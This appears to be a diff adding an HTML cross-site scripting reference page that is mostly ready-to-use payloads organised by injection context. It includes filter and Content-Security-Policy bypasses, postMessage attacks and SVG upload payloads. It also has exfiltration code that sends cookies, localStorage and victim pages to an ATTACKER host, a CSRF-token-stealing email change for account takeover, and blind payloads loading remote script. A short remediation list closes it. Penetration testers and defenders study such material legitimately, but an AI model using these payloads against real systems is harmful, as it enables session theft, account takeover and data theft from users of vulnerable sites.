@@ -1,0 +1,294 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cross-site scripting — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">X<span>SS</span></div>
+  <span class="tag">XSS reference · by context</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Cross-site scripting — Reference</h1>
+    <div class="sub">Find where your text lands, then use the payload for that place</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>cross-site scripting</strong>. It is organised by the question that decides everything: where, exactly, does your text end up in the page? Use only on systems you are authorized to test. <code>ATTACKER</code> stands for a server you control.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Send a marker nobody else would type:        zqx7"'&lt;&gt;</span><span class="ln">2. Find it in the response (view source, not the rendered page) and in the DOM (inspector).</span><span class="ln">3. Note what came back changed:  &lt;  &gt;  "  '  \  encoded, removed or escaped?</span><span class="ln">4. Name the context (next table) and pick the smallest payload that leaves it.</span><span class="ln">5. Prove impact: read something that belongs to another user, do not stop at an alert.</span></code></pre>
+<blockquote>
+<p>A payload that works in your browser proves that the page is vulnerable. The finding is what it can do in somebody else's: steal a session, read their pages, act as them.</p>
+</blockquote>
+<h1 id="contexts">Where does my text land?</h1>
+<table>
+<thead><tr><th>I see my marker...</th><th>Context</th><th>Section</th></tr></thead>
+<tbody>
+<tr><td>between tags: <code>&lt;p&gt;zqx7&lt;/p&gt;</code></td><td>HTML</td><td><a href="#html-between-tags">HTML, between tags</a></td></tr>
+<tr><td>in a quoted attribute: <code>value="zqx7"</code></td><td>Attribute</td><td><a href="#inside-an-attribute">Inside an attribute</a></td></tr>
+<tr><td>in a <code>&lt;script&gt;</code> block: <code>var q = 'zqx7'</code></td><td>JavaScript string</td><td><a href="#inside-a-script">Inside a script</a></td></tr>
+<tr><td>in <code>href</code>, <code>src</code>, <code>action</code></td><td>URL</td><td><a href="#links-and-urls">Links and URLs</a></td></tr>
+<tr><td>nowhere in the response, but on the page</td><td>DOM</td><td><a href="#dom">DOM</a></td></tr>
+<tr><td>on a page I cannot see</td><td>Blind</td><td><a href="#blind">Blind</a></td></tr>
+</tbody>
+</table>
+<h1 id="payloads-by-context">Payloads by context</h1>
+<h2 id="html-between-tags">HTML, between tags</h2>
+<p>Nothing to break out of. If <code>&lt;</code> survives, any element does.</p>
+<pre><code><span class="ln">&lt;script&gt;alert(document.domain)&lt;/script&gt;</span><span class="ln">&lt;img src=x onerror=alert(document.domain)&gt;</span><span class="ln">&lt;svg onload=alert(document.domain)&gt;</span><span class="ln">&lt;details open ontoggle=alert(document.domain)&gt;</span><span class="ln">&lt;body onpageshow=alert(document.domain)&gt;</span></code></pre>
+<p>Inside <code>&lt;title&gt;</code>, <code>&lt;textarea&gt;</code>, <code>&lt;style&gt;</code>, <code>&lt;noscript&gt;</code> or an HTML comment the text is not parsed as markup. Close the element first:</p>
+<pre><code><span class="ln">&lt;/title&gt;&lt;script&gt;alert(1)&lt;/script&gt;</span><span class="ln">&lt;/textarea&gt;&lt;img src=x onerror=alert(1)&gt;</span><span class="ln">--&gt;&lt;img src=x onerror=alert(1)&gt;</span></code></pre>
+<h2 id="inside-an-attribute">Inside an attribute</h2>
+<p>Test the quote that delimits the value. If it survives, you can add attributes even when <code>&lt;</code> and <code>&gt;</code> are encoded.</p>
+<pre><code><span class="ln"><span class="c-cmt"># The quote and the brackets survive: leave the tag</span></span><span class="ln">"&gt;&lt;img src=x onerror=alert(1)&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Only the quote survives: stay in the tag, add a handler that fires by itself</span></span><span class="ln">" autofocus onfocus=alert(1) x="</span><span class="ln">" onfocus=alert(1) autofocus tabindex=1 x="</span><span class="ln">' autofocus onfocus=alert(1) x='</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Handlers that need the user (lower impact, still a finding)</span></span><span class="ln">" onmouseover=alert(1) x="</span><span class="ln">" accesskey=x onclick=alert(1) x="</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># No quotes around the value: a space is enough</span></span><span class="ln">x onfocus=alert(1) autofocus</span></code></pre>
+<blockquote>
+<p>Inside an attribute the browser decodes HTML entities before using the value. In an event handler or a <code>javascript:</code> URL, <code>&amp;#39;</code> is a quote again.</p>
+</blockquote>
+<h2 id="inside-a-script">Inside a script</h2>
+<p>Look at what the page does to <code>'</code>, <code>"</code>, <code>\</code>, <code>&lt;</code> and newlines.</p>
+<pre><code><span class="ln"><span class="c-cmt"># Nothing is escaped: close the string, run code, comment the rest</span></span><span class="ln">';alert(1)//</span><span class="ln">'-alert(1)-'</span><span class="ln">"-alert(1)-"</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># The quote is escaped (\') but the backslash is not: your backslash eats theirs</span></span><span class="ln">\';alert(1)//</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Quotes are escaped properly but &lt; is not: leave the whole script block</span></span><span class="ln">&lt;/script&gt;&lt;img src=x onerror=alert(1)&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Inside a template literal (backticks): no quote needed</span></span><span class="ln">${alert(1)}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Your own code may not contain quotes</span></span><span class="ln">alert(String.fromCharCode(88,83,83))      alert(/XSS/.source)      alert`1`</span><span class="ln">fetch(`//ATTACKER/c?${document.cookie}`)</span></code></pre>
+<blockquote>
+<p>The HTML parser finds <code>&lt;/script&gt;</code> before the JavaScript parser sees anything, so that sequence ends the block even inside a string.</p>
+</blockquote>
+<h2 id="links-and-urls">Links and URLs</h2>
+<p>A URL you control is code if the scheme is <code>javascript:</code>. It runs when the link is followed.</p>
+<pre><code><span class="ln">javascript:alert(document.domain)</span><span class="ln"><span class="c-cmt"># Filters that look for "http://" somewhere, or for a valid-looking host</span></span><span class="ln">javascript:alert(1)//http://example.com</span><span class="ln">javascript://example.com/%0aalert(1)</span><span class="ln"><span class="c-cmt"># Filters that look for the word</span></span><span class="ln">JaVaScRiPt:alert(1)          java&amp;#x09;script:alert(1)         &amp;#106;avascript:alert(1)</span><span class="ln"><span class="c-cmt"># Other places that take a URL</span></span><span class="ln">&lt;iframe src="javascript:alert(1)"&gt;     &lt;form action="javascript:alert(1)"&gt;&lt;button&gt;go</span><span class="ln">&lt;a href="data:text/html,&lt;script&gt;alert(1)&lt;/script&gt;"&gt;     (runs in a blank origin: no cookies)</span></code></pre>
+<h2 id="dom">DOM: the page does it to itself</h2>
+<p>The server never sees the payload, or sees it and returns it harmlessly. A script on the page reads it from a <strong>source</strong> and writes it into a <strong>sink</strong>. Read the scripts.</p>
+<table>
+<thead><tr><th>Sources (you control)</th><th>Sinks (dangerous)</th></tr></thead>
+<tbody>
+<tr><td><code>location.hash</code>, <code>location.search</code>, <code>location.href</code></td><td><code>innerHTML</code>, <code>outerHTML</code>, <code>insertAdjacentHTML</code></td></tr>
+<tr><td><code>document.referrer</code>, <code>window.name</code></td><td><code>document.write</code>, <code>document.writeln</code></td></tr>
+<tr><td><code>postMessage</code> data</td><td><code>eval</code>, <code>setTimeout("...")</code>, <code>new Function</code></td></tr>
+<tr><td><code>localStorage</code>, cookies</td><td><code>location = ...</code>, <code>a.href = ...</code>, <code>iframe.src = ...</code></td></tr>
+<tr><td></td><td>jQuery: <code>$(...)</code>, <code>.html()</code>, <code>.append()</code></td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln"><span class="c-cmt"># innerHTML does not run &lt;script&gt;, everything else works</span></span><span class="ln">#&lt;img src=x onerror=alert(1)&gt;</span><span class="ln">#city=&lt;svg onload=alert(1)&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># document.write does run &lt;script&gt;</span></span><span class="ln">?q=&lt;script&gt;alert(1)&lt;/script&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># The sink is a URL</span></span><span class="ln">#javascript:alert(1)</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># The sink is eval / setTimeout with a string</span></span><span class="ln">#1;alert(1)</span></code></pre>
+<pre><code><span class="ln"><span class="c-cmt"># Find sinks fast in the page's scripts</span></span><span class="ln">grep -nE "innerHTML|outerHTML|document\.write|insertAdjacentHTML|eval\(|setTimeout\(|location\s*=" *.js</span></code></pre>
+<h2 id="postmessage">postMessage</h2>
+<p>A page that listens for messages must check who sent them. Look for the listener and for the missing <code>event.origin</code> test.</p>
+<pre><code><span class="ln">window.addEventListener('message', e =&gt; { box.innerHTML = e.data.html })     // no origin check</span></code></pre>
+<p>Any other window can send that message: a frame you host, or a window you open.</p>
+<pre><code><span class="ln">&lt;!-- hosted on ATTACKER --&gt;</span><span class="ln">&lt;script&gt;</span><span class="ln">onclick = () =&gt; {                                   // window.open needs a click</span><span class="ln">  const w = open('https://TARGET/page-with-listener');</span><span class="ln">  setTimeout(() =&gt; w.postMessage({html: '&lt;img src=x onerror=alert(document.domain)&gt;'}, '*'), 1500);</span><span class="ln">};</span><span class="ln">&lt;/script&gt;</span><span class="ln blank">&nbsp;</span><span class="ln">&lt;!-- or in a frame, when the target can be framed and does not need its cookies --&gt;</span><span class="ln">&lt;iframe src="https://TARGET/page" onload="this.contentWindow.postMessage({html:'&lt;img src=x onerror=alert(1)&gt;'},'*')"&gt;</span></code></pre>
+<blockquote>
+<p>In a frame on another site the target usually loads without its cookies (SameSite). A window opened with <code>window.open</code> is a top-level page and keeps them.</p>
+</blockquote>
+<h2 id="stored">Stored</h2>
+<p>Same contexts, different delivery: the payload is saved and runs for everyone who opens the page. No link to send. List every place that shows text written by users:</p>
+<pre><code><span class="ln">comments, reviews, messages         profile fields (name, bio, website, avatar)</span><span class="ln">file names, upload metadata         support tickets, contact forms, order notes</span><span class="ln">headers that end up in a log panel: User-Agent, Referer, X-Forwarded-For</span></code></pre>
+<h2 id="uploads">Uploads</h2>
+<p>A file served from the application's own origin with an active type is a page of that origin.</p>
+<pre><code><span class="ln">&lt;!-- x.svg: an image when embedded with &lt;img&gt;, a document when opened directly --&gt;</span><span class="ln">&lt;svg xmlns="http://www.w3.org/2000/svg"&gt;</span><span class="ln">  &lt;script&gt;fetch('https://ATTACKER/c?' + document.cookie)&lt;/script&gt;</span><span class="ln">&lt;/svg&gt;</span></code></pre>
+<p>Also worth trying: <code>.html</code>, <code>.htm</code>, <code>.xml</code>, <code>.xhtml</code>, a file with no extension (the browser sniffs it) and a correct image with the payload in a field that the page later prints (EXIF, file name).</p>
+<h1 id="getting-past-defences">Getting past defences</h1>
+<h2 id="filters">Filters</h2>
+<p>Find out what the filter removes, then what it forgot. One probe per idea.</p>
+<pre><code><span class="ln"><span class="c-cmt"># It removes &lt;script&gt;: use a handler</span></span><span class="ln">&lt;img src=x onerror=alert(1)&gt;</span><span class="ln"><span class="c-cmt"># It removes handlers after a space: other separators are legal</span></span><span class="ln">&lt;svg/onload=alert(1)&gt;          &lt;img src="x"onerror=alert(1)&gt;         &lt;img/src="x"/onerror=alert(1)&gt;</span><span class="ln"><span class="c-cmt"># It matches case, or matches once</span></span><span class="ln">&lt;ScRiPt&gt;alert(1)&lt;/sCrIpT&gt;      &lt;scr&lt;script&gt;ipt&gt;alert(1)&lt;/scr&lt;/script&gt;ipt&gt;</span><span class="ln"><span class="c-cmt"># It knows the common handlers</span></span><span class="ln">onpointerenter  onanimationstart  ontoggle  onbeforetoggle  onfocusin  onauxclick  oncontentvisibilityautostatechange</span><span class="ln"><span class="c-cmt"># It blocks words inside your code</span></span><span class="ln">window['al'+'ert'](1)          top[/al/.source+/ert/.source](1)      eval(atob('YWxlcnQoMSk='))</span><span class="ln"><span class="c-cmt"># It blocks parentheses</span></span><span class="ln">alert`1`                       onerror=alert;throw 1                  location='javascript:alert\x281\x29'</span><span class="ln"><span class="c-cmt"># It blocks spaces</span></span><span class="ln">&lt;svg/onload=alert(1)&gt;          &lt;img%09src=x%0conerror=alert(1)&gt;</span></code></pre>
+<h2 id="csp">Content-Security-Policy</h2>
+<p>Read the header before anything else. Each directive is a list of what is allowed, and whatever it forgets is open.</p>
+<table>
+<thead><tr><th>The policy says</th><th>What still works</th></tr></thead>
+<tbody>
+<tr><td><code>script-src 'self'</code></td><td>A file on the site whose content you control: an upload, or a <strong>JSONP</strong> endpoint: <code>&lt;script src="/api?callback=alert(1)//"&gt;</code></td></tr>
+<tr><td><code>script-src 'unsafe-inline'</code></td><td>Everything. It only looks like a policy.</td></tr>
+<tr><td><code>script-src https://cdn.example</code></td><td>Any script on that host: old libraries with gadgets, JSONP, uploaded files</td></tr>
+<tr><td><code>script-src 'nonce-...'</code> with no <code>base-uri</code></td><td><code>&lt;base href="https://ATTACKER/"&gt;</code>: scripts with a relative <code>src</code> are now loaded from your server, and they carry the nonce</td></tr>
+<tr><td>a nonce that is the same on every response</td><td>Reuse it: <code>&lt;script nonce="THE-NONCE"&gt;</code></td></tr>
+<tr><td><code>default-src 'self'</code> and no <code>form-action</code></td><td>Send data out with a form: <code>&lt;form action=https://ATTACKER&gt;</code></td></tr>
+<tr><td>no <code>frame-ancestors</code></td><td>The page can be framed (clickjacking, postMessage)</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln"><span class="c-cmt"># default-src / connect-src block fetch and images to your server? Navigation is not covered.</span></span><span class="ln">location = 'https://ATTACKER/c?' + encodeURIComponent(data)</span><span class="ln"><span class="c-cmt"># ...or leave the data inside the application, where you can read it later</span></span><span class="ln">fetch('/comments', {method: 'POST', body: new URLSearchParams({text: data})})</span></code></pre>
+<blockquote>
+<p>After a <code>&lt;base&gt;</code> tag, relative URLs in your own script change as well. Use absolute URLs for the target once you have moved the base.</p>
+</blockquote>
+<h2 id="httponly">HttpOnly</h2>
+<p><code>document.cookie</code> does not show HttpOnly cookies, so the session cannot be copied. It does not have to be: your script already runs in the victim's browser and every request it makes carries that cookie. See <a href="#ride-the-session">Use the session where it is</a>.</p>
+<h1 id="from-alert-to-impact">From alert to impact</h1>
+<h2 id="steal-the-session">Steal the session</h2>
+<pre><code><span class="ln">fetch('https://ATTACKER/c?' + encodeURIComponent(document.cookie))</span><span class="ln">new Image().src = 'https://ATTACKER/c?' + encodeURIComponent(document.cookie)</span><span class="ln">navigator.sendBeacon('https://ATTACKER/c', document.cookie)</span><span class="ln">location = 'https://ATTACKER/c?' + encodeURIComponent(document.cookie)      // loud: the victim leaves the page</span></code></pre>
+<p>Then put the cookie in your own browser (developer tools, Application, Cookies) and open the site. Also worth taking: <code>localStorage</code> and <code>sessionStorage</code> (tokens of single-page apps).</p>
+<pre><code><span class="ln">fetch('https://ATTACKER/c', {method: 'POST', body: JSON.stringify(localStorage)})</span></code></pre>
+<h2 id="ride-the-session">Use the session where it is</h2>
+<pre><code><span class="ln"><span class="c-cmt">// read a page as the victim and send it out</span></span><span class="ln">fetch('/account').then(r =&gt; r.text()).then(t =&gt; fetch('https://ATTACKER/c', {method: 'POST', body: t}))</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt">// act as the victim: take the anti-CSRF token from the form, then post it</span></span><span class="ln">fetch('/account/email').then(r =&gt; r.text()).then(t =&gt; {</span><span class="ln">  const token = t.match(/name="csrf" value="([^"]+)"/)[1];</span><span class="ln">  return fetch('/account/email', {method: 'POST', body: new URLSearchParams({csrf: token, email: 'me@attacker.example'})});</span><span class="ln">})</span></code></pre>
+<h2 id="blind">Blind: somebody else sees it</h2>
+<p>The payload lands on a page you cannot open: a support inbox, an admin panel, a log viewer. Use a payload that calls home and tells you where it ran.</p>
+<pre><code><span class="ln">&lt;script src=https://ATTACKER/x.js&gt;&lt;/script&gt;</span><span class="ln">"&gt;&lt;img src=x onerror="fetch('https://ATTACKER/c',{method:'POST',body:location+'\n'+document.cookie+'\n'+document.body.innerHTML})"&gt;</span></code></pre>
+<p>Work in two steps: first ask for the address and the content of the page, read the menu, then make the victim's browser fetch the pages that matter. Put the payload in every field that a person might read later, each with a different marker, to learn which one fired.</p>
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li>Encode on output, for the context: HTML entities between tags and in quoted attributes,</li>
+</ul>
+<p>JavaScript string escaping (or <code>JSON.stringify</code>) inside scripts. Template engines that encode by default do most of this.</p>
+<ul>
+<li>Never build HTML from strings in the browser: <code>textContent</code> and <code>setAttribute</code> instead of</li>
+</ul>
+<p><code>innerHTML</code>. If users must write HTML, sanitise it with a maintained library (DOMPurify).</p>
+<ul>
+<li>Accept only <code>http:</code> and <code>https:</code> in user-supplied links, checked at the start of the URL.</li>
+<li>Check <code>event.origin</code> in every <code>message</code> listener.</li>
+<li>Serve uploads from another origin, with <code>Content-Disposition: attachment</code> and</li>
+</ul>
+<p><code>X-Content-Type-Options: nosniff</code>.</p>
+<ul>
+<li>Cookies: <code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code>. It limits the damage, it does not remove the bug.</li>
+<li>Content-Security-Policy with nonces or hashes, plus <code>base-uri 'none'</code>, <code>object-src 'none'</code> and</li>
+</ul>
+<p><code>form-action 'self'</code>. A second line of defence, not the first.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
